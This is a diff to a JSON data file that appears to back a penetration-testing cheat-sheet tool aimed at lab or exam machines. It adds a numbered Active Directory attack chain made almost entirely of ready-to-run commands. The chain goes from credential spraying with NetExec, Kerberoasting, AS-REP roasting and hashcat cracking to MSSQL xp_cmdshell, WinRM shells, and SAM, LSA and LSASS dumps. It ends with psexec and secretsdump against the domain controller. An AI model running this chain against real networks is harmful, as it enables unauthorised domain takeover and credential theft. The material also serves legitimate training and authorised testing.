@@ -28979,6 +28979,274 @@
   ]
  },
  {
+  "phase": "Reference: Credential Trail",
+  "kind": "reference",
+  "env": "kali",
+  "tools": [
+   {
+    "label": "NetExec",
+    "url": "https://www.netexec.wiki/"
+   },
+   {
+    "label": "Impacket",
+    "url": "https://github.com/fortra/impacket"
+   }
+  ],
+  "links": [
+   {
+    "label": "The Hacker Recipes – credential dumping",
+    "url": "https://www.thehacker.recipes/ad/movement/credentials/dumping/"
+   }
+  ],
+  "id": "v10-ref-credtrail-chain",
+  "title": "Run this: the whole chain, start credential to the DC",
+  "description": "The trail as one numbered run, in blocks A to G. Work down it; each step says what a hit looks like and which block to go to. The four cards below are the lookup tables behind it.",
+  "objective": "Go from the starting credential to the DC by the shortest route, without skipping the checks that need no shell.",
+  "commands": [
+   {
+    "cmd": "nxc_plus -t $ALL_IPS_CSV -u '<USER>' -p '<PASS>' -d '<DOMAIN>' --matrix",
+    "explanation": "Kali. Every host and protocol in one pass. Pwn3d! on SMB = admin there: go to E. A login with no Pwn3d! is normal for a starting credential: carry on to B",
+    "section": "A · WHAT DOES IT OPEN"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "nxc smb $ALL_IPS -u '<USER>' -p '<PASS>' -d '<DOMAIN>' --continue-on-success",
+    "explanation": "Kali. The same pass with plain nxc",
+    "section": "A · WHAT DOES IT OPEN",
+    "fallback": true,
+    "useWhen": "nxc_plus is not to hand"
+   },
+   {
+    "cmd": "nxc smb $ALL_IPS -u '<USER>' -p '<PASS>' --local-auth --continue-on-success",
+    "explanation": "Kali. The pair as a local account",
+    "section": "A · WHAT DOES IT OPEN",
+    "fallback": true
+   },
+   {
+    "cmd": "impacket-GetUserSPNs '<DOMAIN>'/'<USER>':'<PASS>' -dc-ip $DC_IP -request -outputfile kerberoast.txt",
+    "explanation": "Kali. Kerberoast. Needs only a valid domain login - no shell, no admin. Hashes in kerberoast.txt = go to C",
+    "section": "B · ASK THE DOMAIN (BEFORE ANY HOST WORK)"
+   },
+   {
+    "cmd": "impacket-GetNPUsers '<DOMAIN>'/'<USER>':'<PASS>' -dc-ip $DC_IP -request -outputfile asrep.txt",
+    "explanation": "Kali. AS-REP roast. A $krb5asrep$ line = go to C. 'No entries found' = closed",
+    "section": "B · ASK THE DOMAIN (BEFORE ANY HOST WORK)"
+   },
+   {
+    "cmd": "nxc smb $ALL_IPS -u '<USER>' -p '<PASS>' -d '<DOMAIN>' --shares",
+    "explanation": "Kali. READ on a share that is not ADMIN$, C$, IPC$, NETLOGON or SYSVOL = read every file in it. A password found there = go to D",
+    "section": "B · ASK THE DOMAIN (BEFORE ANY HOST WORK)"
+   },
+   {
+    "cmd": "bloodhound-python -u '<USER>' -p '<PASS>' -d '<DOMAIN>' -ns $DC_IP -c All --zip",
+    "explanation": "Kali. Collect once, import, mark this account owned. An outbound edge is a path that needs no new password",
+    "section": "B · ASK THE DOMAIN (BEFORE ANY HOST WORK)"
+   },
+   {
+    "cmd": "",
+    "step": true,
+    "explanation": "An edge from your account, or nothing at all from the four checks",
+    "links": [
+     [
+      "v10-ad-paths",
+      "Read the paths"
+     ],
+     [
+      "v3-ad-10",
+      "ACL abuse"
+     ],
+     [
+      "v4-ad-lowpriv",
+      "Low-priv: loot and escalate"
+     ]
+    ],
+    "section": "B · ASK THE DOMAIN (BEFORE ANY HOST WORK)"
+   },
+   {
+    "cmd": "hashcat -m 13100 kerberoast.txt /usr/share/wordlists/rockyou.txt",
+    "explanation": "Kali. Kerberoast hashes. Cracks in minutes when it is the path",
+    "section": "C · CRACK"
+   },
+   {
+    "cmd": "hashcat -m 13100 kerberoast.txt /usr/share/wordlists/rockyou.txt -r /usr/share/hashcat/rules/best66.rule -O",
+    "explanation": "Kali. One rule pass. Still nothing = a red herring: stop, go back to B",
+    "section": "C · CRACK",
+    "fallback": true,
+    "useWhen": "plain rockyou found nothing"
+   },
+   {
+    "cmd": "hashcat -m 18200 asrep.txt /usr/share/wordlists/rockyou.txt",
+    "explanation": "Kali. AS-REP hashes, same rule",
+    "section": "C · CRACK"
+   },
+   {
+    "cmd": "",
+    "step": true,
+    "explanation": "Cracked: add the account and password to Loot and make it the Active cred, so every line below fills with it",
+    "links": [
+     [
+      "v3-ref-4",
+      "Hashcat modes"
+     ]
+    ],
+    "section": "C · CRACK"
+   },
+   {
+    "cmd": "nxc_plus -t $ALL_IPS_CSV -u '<USER>' -p '<PASS>' -d '<DOMAIN>' --matrix",
+    "explanation": "Kali. A again as the new account. A service account is usually admin on the host its service runs on: Pwn3d! = go to E",
+    "section": "D · USE THE NEW CREDENTIAL"
+   },
+   {
+    "cmd": "nxc mssql $ALL_IPS -u '<USER>' -p '<PASS>' -d '<DOMAIN>' --continue-on-success",
+    "explanation": "Kali. Service accounts: MSSQL. A login here is a shell through xp_cmdshell",
+    "section": "D · USE THE NEW CREDENTIAL"
+   },
+   {
+    "cmd": "impacket-mssqlclient '<DOMAIN>'/'<USER>':'<PASS>'@$IP -windows-auth",
+    "explanation": "Kali. Then: enable_xp_cmdshell, xp_cmdshell whoami. Service shell = SeImpersonate = Potato to SYSTEM = go to E",
+    "section": "D · USE THE NEW CREDENTIAL",
+    "fallback": true,
+    "useWhen": "MSSQL accepted the login"
+   },
+   {
+    "cmd": "evil-winrm -i $IP -u '<USER>' -p '<PASS>'",
+    "explanation": "Kali. WinRM says Pwn3d! but SMB does not: a user shell. Loot and escalate on the host, then go to E",
+    "section": "D · USE THE NEW CREDENTIAL"
+   },
+   {
+    "cmd": "",
+    "step": true,
+    "explanation": "A shell that is not admin yet",
+    "links": [
+     [
+      "v4-ad-lowpriv",
+      "Loot as the user"
+     ],
+     [
+      "v3-sa-37",
+      "winPEAS"
+     ],
+     [
+      "v3-sa-39",
+      "Potato"
+     ]
+    ],
+    "section": "D · USE THE NEW CREDENTIAL"
+   },
+   {
+    "cmd": "",
+    "step": true,
+    "explanation": "No new access anywhere: run B again as this account - a new account sees new SPNs, shares and edges",
+    "links": [
+     [
+      "v3-ad-newcred-loop",
+      "New cred loop"
+     ]
+    ],
+    "section": "D · USE THE NEW CREDENTIAL"
+   },
+   {
+    "cmd": "impacket-secretsdump '<DOMAIN>'/'<USER>':'<PASS>'@$IP",
+    "explanation": "Kali. SAM, LSA secrets and cached logons in one run",
+    "section": "E · ADMIN ON A HOST: DUMP"
+   },
+   {
+    "cmd": "nxc smb $IP -u '<USER>' -p '<PASS>' -d '<DOMAIN>' -M lsassy",
+    "explanation": "Kali. LSASS: whoever is logged on. A Domain Admin here ends the set",
+    "section": "E · ADMIN ON A HOST: DUMP"
+   },
+   {
+    "cmd": "nxc smb $IP -u '<USER>' -p '<PASS>' -d '<DOMAIN>' --sam --lsa",
+    "explanation": "Kali. The same stores through nxc",
+    "section": "E · ADMIN ON A HOST: DUMP",
+    "fallback": true,
+    "useWhen": "secretsdump was refused or died half way"
+   },
+   {
+    "cmd": "nxc smb $IP -u '<USER>' -p '<PASS>' -d '<DOMAIN>' --interfaces",
+    "explanation": "Kali. A second address = a subnet you cannot reach yet: pivot before the next spray",
+    "section": "E · ADMIN ON A HOST: DUMP"
+   },
+   {
+    "cmd": "",
+    "step": true,
+    "explanation": "Second interface found",
+    "links": [
+     [
+      "v3-pivot-0",
+      "Ligolo pivot"
+     ]
+    ],
+    "section": "E · ADMIN ON A HOST: DUMP"
+   },
+   {
+    "cmd": "",
+    "step": true,
+    "explanation": "Find each thing the dump printed in the table and follow its row",
+    "links": [
+     [
+      "v10-ref-credtrail-dump",
+      "After the dump: the table"
+     ]
+    ],
+    "section": "F · READ THE DUMP"
+   },
+   {
+    "cmd": "nxc smb $ALL_IPS -u '<USER>' -p '<PASS>' --local-auth --continue-on-success",
+    "explanation": "Kali. Local Administrator hash from SAM, set as the Active cred. Pwn3d! on another host = dump that host (E)",
+    "section": "F · READ THE DUMP"
+   },
+   {
+    "cmd": "nxc smb $ALL_IPS -u '<USER>' -p '<PASS>' -d '<DOMAIN>' --continue-on-success",
+    "explanation": "Kali. A domain user or service account from LSASS or LSA secrets, set as the Active cred. Pwn3d! = dump that host (E); only a login = back to B as it",
+    "section": "F · READ THE DUMP"
+   },
+   {
+    "cmd": "hashcat -m 2100 dcc2.hash /usr/share/wordlists/rockyou.txt",
+    "explanation": "Kali. Cached logons cannot be passed. Crack, then treat as a domain user",
+    "section": "F · READ THE DUMP",
+    "fallback": true,
+    "useWhen": "the dump gave only $DCC2$ hashes"
+   },
+   {
+    "cmd": "nxc smb $DC_IP -u '<USER>' -p '<PASS>' -d '<DOMAIN>'",
+    "explanation": "Kali. Pwn3d! on the DC = you hold a Domain Admin",
+    "section": "G · THE DC"
+   },
+   {
+    "cmd": "impacket-psexec '<DOMAIN>'/'<USER>':'<PASS>'@$DC_IP",
+    "explanation": "Kali. SYSTEM shell on the DC for proof.txt",
+    "section": "G · THE DC"
+   },
+   {
+    "cmd": "impacket-secretsdump '<DOMAIN>'/'<USER>':'<PASS>'@$DC_IP -just-dc-user Administrator",
+    "explanation": "Kali. The domain Administrator hash: it opens every other host for the remaining proofs",
+    "section": "G · THE DC"
+   },
+   {
+    "cmd": "",
+    "step": true,
+    "explanation": "Collect every proof",
+    "links": [
+     [
+      "v4-ad-takeover",
+      "Domain takeover"
+     ],
+     [
+      "v3-ad-16",
+      "All proofs"
+     ]
+    ],
+    "section": "G · THE DC"
+   }
+  ],
+  "workflow": true,
+  "expected": "The loop is B → C → D → E → F, then D again with whatever the dump gave. It ends when G says Pwn3d! on the DC.",
+  "interpretation": "Order matters more than technique. Ask the domain first (B) with every account you get: it costs minutes and has been the intended path. Work a host only when a credential is admin on it or nothing else is left. Every new credential goes back through A and B before anything else.",
+  "priority": 0
+ },
+ {
   "id": "v10-ref-credtrail-start",
   "phase": "Reference: Credential Trail",
   "title": "1 · Start: what is this credential on each host?",
@@ -29125,7 +29393,8 @@
     "cmd": "nxc smb $DC_IP -u '' -p '' --users"
    }
   ],
-  "priority": 1
+  "priority": 1,
+  "leadsOpen": true
  },
  {
   "id": "v10-ref-credtrail-dump",
@@ -29329,7 +29598,8 @@
     "cmd": "nxc winrm $ALL_IPS -u '<USER>' -p '<PASS>' --local-auth --continue-on-success"
    }
   ],
-  "priority": 2
+  "priority": 2,
+  "leadsOpen": true
  },
  {
   "id": "v10-ref-credtrail",
@@ -29606,7 +29876,8 @@
     "why": "which hashes pass and which must be cracked"
    }
   ],
-  "priority": 3
+  "priority": 3,
+  "leadsOpen": true
  },
  {
   "phase": "Reference: Credential Trail",
@@ -29842,7 +30113,8 @@
     "cmd": "ls -la /tmp/krb5cc_* /etc/krb5.keytab"
    }
   ],
-  "priority": 4
+  "priority": 4,
+  "leadsOpen": true
  },
  {
   "id": "v3-ref-5",
